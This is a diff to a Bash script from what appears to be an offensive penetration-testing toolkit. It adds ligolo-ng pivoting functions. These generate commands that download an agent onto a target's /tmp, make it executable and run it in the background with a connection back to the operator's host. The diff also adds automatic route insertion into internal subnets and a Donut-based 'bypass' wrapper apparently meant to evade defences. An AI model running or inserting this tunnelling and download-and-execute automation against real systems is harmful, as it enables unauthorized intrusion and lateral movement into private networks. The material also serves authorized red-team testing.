@@ -354,6 +354,7 @@ configure_proxychains() {
     else
         echo "Proxychains already configured for $proxy_target:$proxy_port"
     fi
+    echo "Proxy configured for $proxy_target:$proxy_port"
 }
 
 configure_proxychains_chisel() {
@@ -574,15 +575,21 @@ run_ligolo() {
 }
 
 ligolo_add_route() {
-    if [[ -z "$1" ]]; then
+    local route="$1"
+    if [[ -z "$route" ]]; then
         echo "No route specified for ligolo."
-        return 1
+        if [[ -z $internal_subnet ]]; then
+            echo "No internal subnet specified."
+            return
+        fi
+        route=$internal_subnet.0/24
+        echo "Defaulting to route $route"
     fi
-    echo "Adding route $1 to Ligolo interface"
-    if sudo /usr/bin/ip route show | grep -q "$1"; then
-        echo "Route $1 already exists."
+    echo "Adding route $route to Ligolo interface"
+    if sudo /usr/bin/ip route show | grep -q "$route"; then
+        echo "Route $route already exists."
     else
-        sudo /usr/bin/ip route add "$1" dev ligolo
+        sudo /usr/bin/ip route add "$route" dev ligolo
     fi
 }
 
@@ -607,14 +614,28 @@ download_ligolo() {
 
 }
 
+get_ligolo_agent_commands_windows() {
+    get_ligolo_agent_commands
+}
+
 get_ligolo_agent_commands() {
     set_windows_temp_dir
     local ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
     echo "Ligolo proxy is running on port $ligolo_proxy_port"
-    local command="$temp_dir\\agent.exe --connect $host_ip:$ligolo_proxy_port --ignore-cert"
+    local command="$temp_dir\\agent.exe --connect $host_ip:$ligolo_proxy_port --ignore-cert"    
     generate_windows_download "agent.exe" "$temp_dir\\agent.exe"
     echo "$command"
     agent_command="$command"
+}
+
+get_ligolo_agent_commands_linux() {
+    ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
+    echo "Ligolo proxy is running on port $ligolo_proxy_port"
+    agent_command="/tmp/agent --connect $host_ip:$ligolo_proxy_port --ignore-cert &"
+    local command=$(generate_linux_download "agent" "/tmp/agent")
+    command+="; chmod +x /tmp/agent;"
+    command+="$agent_command"
+    echo "$command"
 }
 
 get_ligolo_proxy_commands() {
@@ -629,4 +650,32 @@ ligolo_agent_bypass() {
     agent_command=$(echo "$agent_command" | sed -E 's/.*\\agent.exe//')
     local target_binary_arguments="$agent_command"
     create_donut_bypass
+}
+
+perform_pivot() {
+    if [[ -z "$pivot_agent_os" ]]; then
+        pivot_agent_os="linux"
+        echo "Pivot agent OS not specified, defaulting to linux."
+    fi
+    run_ligolo    
+    if [[ "$pivot_agent_os" == *"linux"* ]]; then
+        get_ligolo_agent_commands_linux
+    fi
+    if [[ "$pivot_agent_os" == *"windows"* ]]; then
+        get_ligolo_agent_commands_windows
+    fi
+    get_ligolo_proxy_commands
+    if [[ -z $pivot_agent_ip ]]; then
+        echo "Pivot agent IP not specified, unable to determine if connected"
+        return 1
+    fi
+    echo "pivot_agent_ip: $pivot_agent_ip, ligolo_proxy_port: $ligolo_proxy_port"
+    if ss -tpn | grep "$pivot_agent_ip" | grep ":$ligolo_proxy_port"; then
+        echo "Pivot agent is connected to Ligolo proxy."
+    else
+        echo "Pivot agent is not connected to Ligolo proxy."
+        exit 1
+    fi
+    ligolo_add_route "$1"
+
 }
